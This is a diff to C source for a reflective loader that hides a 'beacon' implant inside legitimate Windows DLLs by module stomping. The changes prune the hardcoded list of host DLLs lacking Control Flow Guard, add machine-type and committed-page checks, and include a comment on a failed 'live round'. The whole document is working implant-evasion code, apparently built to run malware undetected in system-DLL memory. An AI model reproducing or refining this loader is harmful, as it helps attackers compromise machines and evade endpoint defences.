@@ -53,7 +53,7 @@ typedef unsigned long long BW_QWORD;
 
 #if defined(_M_X64)
 typedef unsigned long long BW_PTR;                  /* pointer-sized unsigned */
-#define BW_HOSTS            4
+#define BW_HOSTS            3
 #define BW_PEB()            ((BW_PTR)__readgsqword(0x60))
 #define BW_PEB_LDR          0x18                    /* PEB->Ldr */
 #define BW_LDR_INLOAD       0x10                    /* Ldr->InLoadOrderModuleList */
@@ -314,8 +314,7 @@ static __forceinline void * bw_find_module(const unsigned short * want) {
 static __forceinline DWORD bw_host_size(int k) {
 #if defined(_M_X64)
     if (k == 0) return 0x0CE000;      /* UIRibbonRes.dll */
-    if (k == 1) return 0x0E2000;      /* fhuxpresentation.dll */
-    if (k == 2) return 0x11C000;      /* shellstyle.dll */
+    if (k == 1) return 0x11C000;      /* shellstyle.dll */
     return 0x598000;                  /* spwizimg.dll */
 #else
     if (k == 0) return 0x083000;      /* msjetoledb40.dll */
@@ -658,7 +657,17 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
      * and the Guard-CF flag is checked on the loaded image too, in case a
      * later Windows build ships one of them instrumented.
      * Since the UDC2 scratch buffers left .data (beacon_udc2.cpp) the beacon
-     * image is 0xC2000 (x64) / 0x7E000 (x86), the rl0k sleeve 0xD0000. */
+     * image is 0xC2000 (x64) / 0x7E000 (x86), the rl0k sleeve 0xD0000.
+     *
+     * What a DLL has to be to be in this list, all checked on the files of
+     * Windows 10 19044 (_re/host_candidates.py): built for this architecture,
+     * not Guard CF, and with every page of its image backed by a section.
+     * That leaves three on x64 (415 x64 DLLs of these sizes are Guard CF),
+     * so the x64 window is the whole list. The first live round of this
+     * (2026-12-06) had a 32-bit file in the x64 list, picked without the
+     * machine test: it mapped, the beacon died at once, and the candidate
+     * checks below now ask for the machine and for every page of the span
+     * committed. */
     {
         DWORD seed = nth->FileHeader.PointerToSymbolTable;
         DWORD first = 0;
@@ -692,14 +701,10 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
             if (k == 0) {        /* UIRibbonRes.dll      0x0ce000, nocfg, 2 sections */
                 wq[0] = 0x0069005200490055ULL; wq[1] = 0x006E006F00620062ULL;
                 wq[2] = 0x002E007300650052ULL; wq[3] = 0x0000006C006C0064ULL;
-            } else if (k == 1) { /* fhuxpresentation.dll  0x0e2000, nocfg, 3 sections */
-                wq[0] = 0x0078007500680066ULL; wq[1] = 0x0073006500720070ULL;
-                wq[2] = 0x00610074006E0065ULL; wq[3] = 0x006E006F00690074ULL;
-                wq[4] = 0x006C006C0064002EULL; wq[5] = 0x0000000000000000ULL;
-            } else if (k == 2) { /* shellstyle.dll       0x11c000, nocfg */
+            } else if (k == 1) { /* shellstyle.dll       0x11c000, nocfg, 2 sections */
                 wq[0] = 0x006C006500680073ULL; wq[1] = 0x007900740073006CULL;
                 wq[2] = 0x0064002E0065006CULL; wq[3] = 0x00000000006C006CULL;
-            } else {             /* spwizimg.dll         0x598000, nocfg */
+            } else {             /* spwizimg.dll         0x598000, nocfg, 2 sections */
                 wq[0] = 0x0069007700700073ULL; wq[1] = 0x0067006D0069007AULL;
                 wq[2] = 0x006C006C0064002EULL; wq[3] = 0x0000000000000000ULL;
             }
@@ -741,7 +746,9 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
                 continue;
             }
             cand_nth = (IMAGE_NT_HEADERS *)(cand + *(DWORD *)(cand + 0x3C));
-            if (*(DWORD *)cand_nth != IMAGE_NT_SIGNATURE) {
+            if (*(DWORD *)cand_nth != IMAGE_NT_SIGNATURE
+                || cand_nth->FileHeader.Machine != BW_MACHINE
+                || cand_nth->OptionalHeader.Magic != BW_OPT_MAGIC) {
                 if (pFL) pFL(h);
                 continue;
             }
@@ -751,11 +758,28 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
                 if (pFL) pFL(h);
                 continue;
             }
-            if (!pVQ(cand, &mbi, sizeof(mbi)) ||
-                mbi.State != MEM_COMMIT ||
-                mbi.AllocationBase != cand) {
-                if (pFL) pFL(h);
-                continue;
+            /* every page the beacon will cover has to be committed in this
+             * mapping already: the pages are made writable with VirtualProtect
+             * below, which needs them committed, and nothing can commit a page
+             * inside an image - a DLL whose sections leave a hole keeps that
+             * hole MEM_RESERVE */
+            {
+                unsigned char * q = cand;
+                int solid = 1;
+                while (q < cand + size_of_image) {
+                    if (!pVQ(q, &mbi, sizeof(mbi))
+                        || mbi.State != MEM_COMMIT
+                        || mbi.AllocationBase != cand
+                        || (mbi.Protect & (PAGE_NOACCESS | PAGE_GUARD)) != 0) {
+                        solid = 0;
+                        break;
+                    }
+                    q = (unsigned char *)mbi.BaseAddress + mbi.RegionSize;
+                }
+                if (!solid) {
+                    if (pFL) pFL(h);
+                    continue;
+                }
             }
             sc_base = cand;
             sc_span = cand_soi;
